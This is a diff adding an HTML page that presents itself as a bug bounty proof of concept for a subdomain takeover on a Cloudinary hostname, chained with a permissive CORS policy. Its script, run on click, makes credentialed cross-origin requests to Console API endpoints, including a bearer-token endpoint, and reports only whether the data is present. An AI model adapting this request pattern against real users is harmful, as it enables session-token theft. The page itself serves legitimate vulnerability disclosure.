@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="robots" content="noindex,nofollow,noarchive">
+<title>Authorized Security Research - Bugcrowd PoC</title>
+<style>
+ body{font:15px/1.6 -apple-system,Segoe UI,Roboto,Arial,sans-serif;max-width:760px;margin:40px auto;padding:0 20px;color:#222}
+ .box{border:2px solid #c00;background:#fff5f5;padding:16px 20px;border-radius:6px}
+ code,pre{background:#f4f4f4;padding:2px 6px;border-radius:4px;font-size:13px}
+ pre{padding:12px;overflow:auto;white-space:pre-wrap;word-break:break-all}
+ button{font-size:15px;padding:10px 18px;cursor:pointer}
+ .muted{color:#666;font-size:13px}
+</style>
+</head>
+<body>
+
+<div class="box">
+<h2>Authorized security research — proof of concept</h2>
+<p><b>This page is a bug bounty proof of concept. It is not malicious and collects nothing.</b></p>
+<ul>
+  <li><b>Researcher:</b> h0pp3r (Bugcrowd)</li>
+  <li><b>Program:</b> Cloudinary</li>
+  <li><b>Issue:</b> dangling GitHub Pages CNAME on this hostname, chained with an
+      overly-broad CORS allow-list on the Console API</li>
+  <li><b>Published:</b> <span id="ts">2026-08-28 11:31 UTC</span></li>
+  <li><b>Contact:</b> via the Bugcrowd report for this submission</li>
+</ul>
+<p class="muted">Cloudinary: to remove this page, delete or repoint the
+<code>ai-exp-pages.cloudinary.com</code> DNS record. Nothing on this page runs
+automatically and no data is transmitted anywhere.</p>
+</div>
+
+<h3>1. Subdomain takeover</h3>
+<p>You are reading content served from
+<code id="host"></code>, a <code>*.cloudinary.com</code> hostname, published by a
+GitHub Pages repository that is not controlled by Cloudinary. Before this PoC the
+same URL returned <code>404 "Site not found &middot; GitHub Pages"</code>.</p>
+
+<h3>2. Why that matters — CORS trusts this origin</h3>
+<p>The Console API grants
+<code>Access-Control-Allow-Credentials: true</code> to any origin ending in
+<code>.cloudinary.com</code>, so script on this page can read a logged-in user's
+Console session data cross-origin, including
+<code>/console/api/v1/auth/login_from_session</code>, which returns a bearer
+token in its response body.</p>
+
+<p><b>Nothing below runs unless you click.</b> The result is printed on this page
+only and is never sent anywhere.</p>
+
+<p><button id="go">Run read-only CORS check against my own session</button></p>
+<pre id="out">(not run)</pre>
+
+<script>
+document.getElementById('host').textContent = location.host;
+document.getElementById('go').addEventListener('click', async function () {
+  var out = document.getElementById('out');
+  out.textContent = 'running...';
+  var lines = [];
+  try {
+    var r = await fetch('https://console.cloudinary.com/console/api/v1/user',
+                        { credentials: 'include' });
+    lines.push('GET /console/api/v1/user  ->  HTTP ' + r.status);
+    if (r.ok) {
+      var u = await r.json();
+      // deliberately redacted: presence is the finding, contents are not needed
+      lines.push('  cross-origin read SUCCEEDED from origin ' + location.origin);
+      lines.push('  account email field present: ' + (u.email ? 'yes' : 'no'));
+    }
+    var t = await fetch('https://console.cloudinary.com/console/api/v1/auth/login_from_session',
+                        { credentials: 'include' });
+    lines.push('GET /console/api/v1/auth/login_from_session  ->  HTTP ' + t.status);
+    if (t.ok) {
+      var j = await t.json();
+      lines.push('  bearer token readable cross-origin: ' +
+                 (j.jwt ? 'YES (length ' + j.jwt.length + ', value withheld)' : 'no'));
+    }
+  } catch (e) {
+    lines.push('blocked / error: ' + e);
+  }
+  lines.push('');
+  lines.push('No data was transmitted off this page.');
+  out.textContent = lines.join('\n');
+});
+</script>
+
+</body>
+</html>
